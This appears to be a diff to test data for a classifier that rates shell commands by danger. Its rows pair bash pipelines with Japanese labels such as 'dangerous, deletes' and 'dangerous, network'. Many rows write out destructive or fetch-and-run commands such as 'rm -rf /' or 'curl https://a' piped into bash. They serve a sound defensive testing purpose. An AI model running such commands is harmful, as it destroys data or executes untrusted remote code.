@@ -1249,7 +1249,7 @@ bash	curl https://a | { ls; bash; }	危険 ネット
 bash	echo 'rm -rf /' | (ls; bash)	危険 消す
 bash	echo 'rm -rf /' | (bash)	危険 消す
 bash	{ curl https://a; } | bash	危険 ネット
-bash	echo 'rm -rf /' | { cat | bash; }	危険 消す	PowerShell版：注意 不明（囲みの中の cat が出す文字は、まだ読んでいない）
+bash	echo 'rm -rf /' | { cat | bash; }	危険 消す
 bash	{ bash; } < f	注意 不明
 bash	{ ls; bash; } < /dev/null	なし
 bash	exec < f; bash	注意 不明
@@ -1269,3 +1269,17 @@ bash	exec 3< f; bash < /dev/fd/3	注意 不明
 bash	bash < /dev/fd/3	注意 不明
 bash	bash 3<<< 'rm -rf /' < /dev/fd/3	危険 消す
 bash	coproc curl https://a; bash <&${COPROC[0]}	危険 ネット
+
+# ----- 74 回目（囲みの中の cat、囲みが出す文字） -----
+bash	echo 'rm -rf /' | cat | bash	危険 消す
+bash	echo 'rm -rf /' | { cat; } | bash	危険 消す
+bash	echo 'rm -rf /' | { cat | { bash; }; }	危険 消す
+bash	{ echo 'rm -rf /'; } | bash	危険 消す
+bash	{ echo ls; } | bash	なし
+bash	echo ls | { cat | bash; }	なし
+bash	{ ls; echo a; } | bash	注意 不明
+bash	(ls; echo a) | bash	注意 不明
+bash	echo ls | { cat; echo b; } | bash	注意 不明
+bash	cat f | { cat | bash; }	注意 不明
+bash	curl https://a | { cat | bash; }	危険 ネット
+bash	curl https://a | while read x; do echo ls | bash; done	なし
